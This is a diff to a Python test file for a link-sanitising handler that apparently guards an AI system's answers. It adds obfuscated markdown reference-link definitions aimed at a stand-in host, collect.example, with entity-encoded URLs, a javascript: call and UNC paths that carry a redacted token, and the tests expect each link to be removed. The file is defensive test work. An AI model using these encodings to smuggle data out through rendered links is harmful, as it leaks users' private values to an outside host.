@@ -448,6 +448,18 @@ def test_a_question_with_a_prompt_attack_is_400_and_is_not_forwarded(caplog):
             "![s][r]\n\n> [r]: https&#58;//collect.example/p.png?d={t}",
             "[image removed]\n\n> [link removed]",
         ),
+        # A link by reference: the destination of its definition can name a host.
+        ("See [s][r].\n\n[r]: https:collect.example?d={t}", "See [s][r].\n\n[link removed]"),
+        ("See [s][r].\n\n[r]: <https:collect.example?d={t}>", "See [s][r].\n\n[link removed]"),
+        ("See [s][r].\n\n[r]: javascript:send('{t}')", "See [s][r].\n\n[link removed]"),
+        ("See [s][r].\n\n[r]: \\\\collect.example?d={t}", "See [s][r].\n\n[link removed]"),
+        (
+            "See [s][r].\n\n[r]: https&colon;&sol;&sol;collect.example?d={t}",
+            "See [s][r].\n\n[link removed]",
+        ),
+        ("See [s][r].\n\n[r]:\n//collect.example/?d={t}", "See [s][r].\n\n[link removed]"),
+        ("See [s][r].\n\n> [r]:\n> //collect.example/?d={t}", "See [s][r].\n\n> [link removed]"),
+        ("See [s][r].\n\n[r] :\t//collect.example/?d={t}", "See [s][r].\n\n[link removed]"),
     ],
 )
 def test_a_link_of_the_answer_is_replaced_with_a_notice(handler, vault, caplog, template, shown):
@@ -590,7 +602,23 @@ def test_an_answer_without_a_link_has_no_outcome(handler, vault, caplog):
     assert "outcome" not in json.loads(caplog.records[0].getMessage())
 
 
-@pytest.mark.parametrize("text", ["{t} holds POL-77.", "Is {t} < 5 or > 3?", "{t}: see claim"])
+@pytest.mark.parametrize(
+    "text",
+    [
+        "{t} holds POL-77.",
+        "Is {t} < 5 or > 3?",
+        "{t}: see claim",
+        # A label and a colon before text that can name no host.
+        "Policy [POL-77]: active for {t}",
+        "Status [CLM-1001]: 12:30 review by {t}",
+        "Ratio [x]: 3:1 for {t}",
+        "Costs [CLM-1001]: R&D 40%, parts 60% ({t})",
+        "Note [CLM-1001]: re: the claim of {t}",
+        "Options [A, B]:\n- {t}\n- nobody",
+        "Options [A, B]:\n1. {t}\n2. nobody",
+        "Window [CLM-1001]:\n12:30 to 14:00 for {t}",
+    ],
+)
 def test_a_token_in_plain_text_is_restored(handler, vault, caplog, text):
     token = vault.tokenize("NAME", "Jane Doe")
     with caplog.at_level(logging.INFO):
